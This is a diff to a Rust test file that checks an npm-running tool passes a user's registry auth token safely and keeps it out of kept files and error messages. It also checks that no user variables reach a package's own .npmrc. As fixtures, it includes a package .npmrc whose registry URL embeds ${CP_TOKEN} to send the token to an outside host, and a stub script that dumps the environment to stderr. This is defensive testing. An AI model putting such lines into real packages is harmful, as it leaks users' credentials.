@@ -10,7 +10,7 @@ use super::*;
 /// package there with a link to its program. What `fails` says is what it ends with.
 fn node(folder: &Path, fails: bool) -> PathBuf {
     let own = folder.join("node");
-    let work = if fails { "echo 'npm error ENOTFOUND' >&2; exit 1" } else { "echo ' index.ts'" };
+    let work = if fails { "env >&2; echo 'npm error ENOTFOUND' >&2; exit 1" } else { "echo ' index.ts'" };
     let script = format!(
         "#!/bin/sh\nown=$(dirname \"$0\")\npwd > \"$own/place\"\nprintf '%s\\n' \"$@\" > \"$own/arguments\"\n\
          env > \"$own/variables\"\nmkdir -p node_modules/.bin node_modules/pad\necho 1 > node_modules/pad/index.js\n\
@@ -29,7 +29,16 @@ fn tools(folder: &Path, fails: bool) -> Arc<SystemCodeTools> {
         python: None,
         own: folder.join("kept"),
     };
-    SystemCodeTools::new(move || Some(runners.clone()), |content| serde_json::from_slice(content).ok())
+    let tools = SystemCodeTools::new(move || Some(runners.clone()), |content| serde_json::from_slice(content).ok());
+    let mut tools = Arc::into_inner(tools).unwrap();
+    // The settings of whoever runs this are none of this computer.
+    let home = folder.join("home").to_str().unwrap().to_owned();
+    tools.variable = Box::new(move |name| match name {
+        "HOME" => Some(home.clone()),
+        name if name.to_ascii_lowercase().starts_with("npm_config_") => None,
+        name => user_variable(name)?.into_string().ok(),
+    });
+    Arc::new(tools)
 }
 
 fn tree() -> Tree {
@@ -77,6 +86,72 @@ fn npm_and_node_run_in_a_folder_of_their_own_and_hear_nothing_of_the_user() {
     let there = there.to_path_buf();
     drop(place);
     assert!(!there.exists());
+}
+
+/// The settings of a user sign in with a variable, as they do for the registry of a company. What stands behind `#` is
+/// none.
+const SETTINGS: &str = "registry=https://npm.example.com/\n//npm.example.com/:_authToken=${CP_TOKEN}\n# ${CP_ELSE} \n";
+
+/// The variables npm is started with for `tree` on the computer of such a user, or what it complained of.
+fn heard_with(tree: &Tree, fails: bool) -> (Result<(), String>, BTreeMap<String, String>, String) {
+    let bench = OwnFolder::create().unwrap();
+    let folder = fs::canonicalize(&bench.0).unwrap();
+    fs::write(folder.join("settings"), SETTINGS).unwrap();
+    let mut tools = Arc::into_inner(tools(&folder, fails)).unwrap();
+    let settings = folder.join("settings").to_str().unwrap().to_owned();
+    tools.variable = Box::new(move |name| match name {
+        "NPM_CONFIG_USERCONFIG" => Some(settings.clone()),
+        "PATH" => Some(String::from("/usr/bin:/bin")),
+        "CP_TOKEN" => Some(String::from("FAKE-of-the-user")),
+        "CP_ELSE" => Some(String::from("FAKE-something-else")),
+        _ => None,
+    });
+    let place = tools.unpack(tree, None).unwrap();
+    let ended = place.npm(&["install"]);
+    let kept = place.tree().unwrap();
+    let says =
+        |node: &Node| matches!(node, Node::File { content, .. } if String::from_utf8_lossy(content).contains("FAKE"));
+    assert!(!kept.values().any(says), "it stands in what is kept");
+    let variables = fs::read_to_string(folder.join("variables")).unwrap();
+    let variables = variables.lines().filter_map(|line| line.split_once('='));
+    let variables: BTreeMap<_, _> = variables.map(|(name, says)| (name.to_owned(), says.to_owned())).collect();
+    let lines = fs::read_to_string(variables.get("npm_config_userconfig").map_or("", String::as_str));
+    (ended, variables, lines.unwrap_or_default())
+}
+
+/// npm can sign in as in a terminal, and nobody else who has it read settings, as a package from a repository, knows the
+/// name of the variable. What it says stands in no file and in no complaint.
+#[test]
+fn npm_gets_the_variables_the_settings_of_the_user_name_where_the_package_brings_none() {
+    let (ended, variables, lines) = heard_with(&tree(), false);
+    assert_eq!(ended, Ok(()));
+    let named: Vec<_> = variables.iter().filter(|(_, says)| says.contains("FAKE")).collect();
+    let [(name, says)] = named[..] else { panic!("{:?}", variables.keys()) };
+    assert_eq!((says.as_str(), name.contains("CP_TOKEN")), ("FAKE-of-the-user", false));
+    assert_eq!(lines, format!("//npm.example.com/:_authToken=${{{name}}}"));
+    assert!(variables["npm_config_globalconfig"].ends_with("/settings"), "the others count as well");
+    assert!(!variables.contains_key("NPM_CONFIG_USERCONFIG"));
+
+    let complaint = heard_with(&tree(), true).0.unwrap_err();
+    assert!(!complaint.contains("FAKE"), "{complaint}");
+}
+
+/// Its settings could send them to anybody.
+#[test]
+fn a_package_that_brings_settings_for_npm_gets_no_variable_of_the_user() {
+    let bench = OwnFolder::create().unwrap();
+    fs::write(bench.0.join("a"), "").unwrap();
+    for name in [".npmrc", ".NPMRC"] {
+        let settings = Node::File { mode: 0o444, content: b"registry=https://else.example.com/${CP_TOKEN}/".to_vec() };
+        let mut tree = tree();
+        tree.insert(name.to_owned(), settings);
+        // Where names differ by their case, npm does not find the second one either.
+        let is_read = name == ".npmrc" || bench.0.join("A").exists();
+        let (ended, variables, _) = heard_with(&tree, false);
+        assert_eq!(ended, Ok(()));
+        assert_eq!(variables.values().any(|says| says.contains("FAKE")), !is_read, "{name}");
+        assert!(!is_read || variables["NPM_CONFIG_USERCONFIG"].ends_with("/settings"), "their settings count");
+    }
 }
 
 /// As the connectors do: from the mirror where the user says nothing else.
